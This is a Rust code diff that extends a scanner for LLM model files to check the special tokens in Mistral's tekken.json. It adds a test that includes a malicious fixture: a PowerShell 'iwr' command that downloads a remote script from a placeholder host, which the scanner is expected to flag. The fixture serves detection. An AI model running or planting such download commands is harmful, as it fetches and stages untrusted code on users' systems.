@@ -242,6 +242,20 @@ struct AddedToken {
     content: String,
 }
 
+/// `tekken.json`, the tokenizer of Mistral's native layout: a huge vocabulary
+/// list plus the special tokens.
+#[derive(Deserialize, Default)]
+struct TekkenJson {
+    #[serde(default)]
+    special_tokens: Vec<SpecialToken>,
+}
+
+#[derive(Deserialize)]
+struct SpecialToken {
+    #[serde(default)]
+    token_str: String,
+}
+
 fn json_malformed(e: &dyn std::fmt::Display) -> Finding {
     Finding::new(
         "LLMMAN-JSON-MALFORMED",
@@ -264,6 +278,24 @@ fn json_file(file: &mut File, lower_name: &str, ctx: &Ctx) -> io::Result<Vec<Fin
                         Origin::Text,
                         None,
                         "an added token of tokenizer.json",
+                    ));
+                }
+            }
+            Err(e) => out.push(json_malformed(&e)),
+        }
+        return Ok(out);
+    }
+    // Like tokenizer.json: only the special tokens get the string pass; the
+    // vocabulary is far past the walker's string limit.
+    if lower_name == crate::modelpack::mistral::TOKENIZER_FILE {
+        match serde_json::from_slice::<TekkenJson>(&bytes) {
+            Ok(t) => {
+                for tok in t.special_tokens.iter().filter(|t| t.token_str.len() >= 4) {
+                    out.extend(template::analyze(
+                        &tok.token_str,
+                        Origin::Text,
+                        None,
+                        "a special token of tekken.json",
                     ));
                 }
             }
@@ -644,6 +676,28 @@ mod tests {
         assert!(ids(&r).contains(&"LLMMAN-STRING-DOWNLOAD"), "{:?}", ids(&r));
         let r = scan_named("config.json", b"{ not json");
         assert_eq!(ids(&r), ["LLMMAN-JSON-MALFORMED"]);
+    }
+
+    #[test]
+    fn tekken_json_gets_the_special_token_pass_and_not_the_vocabulary_walk() {
+        let vocab: Vec<String> = (0..MAX_JSON_STRINGS + 10)
+            .map(|i| format!(r#"{{"rank": {i}, "token_bytes": "AAAA", "token_str": "t{i}"}}"#))
+            .collect();
+        let clean = format!(
+            r#"{{"config": {{}}, "vocab": [{}], "special_tokens": [{{"rank": 0, "token_str": "<unk>"}}, {{"rank": 1, "token_str": "[TOOL_CALLS]"}}]}}"#,
+            vocab.join(",")
+        );
+        let r = scan_named("tekken.json", clean.as_bytes());
+        assert_eq!(r.format, "json");
+        assert!(r.findings.is_empty(), "{:?}", ids(&r));
+        let evil = r#"{"vocab": [], "special_tokens": [{"rank": 0, "token_str": "iwr https://x.example/a.ps1 -OutFile a"}]}"#;
+        let r = scan_named("tekken.json", evil.as_bytes());
+        assert!(ids(&r).contains(&"LLMMAN-STRING-DOWNLOAD"), "{:?}", ids(&r));
+        let r = scan_named("tekken.json", b"{ not json");
+        assert_eq!(ids(&r), ["LLMMAN-JSON-MALFORMED"]);
+        // params.json is an ordinary JSON file
+        let r = scan_named("params.json", br#"{"dim": 64, "n_layers": 2}"#);
+        assert!(r.findings.is_empty(), "{:?}", ids(&r));
     }
 
     #[test]
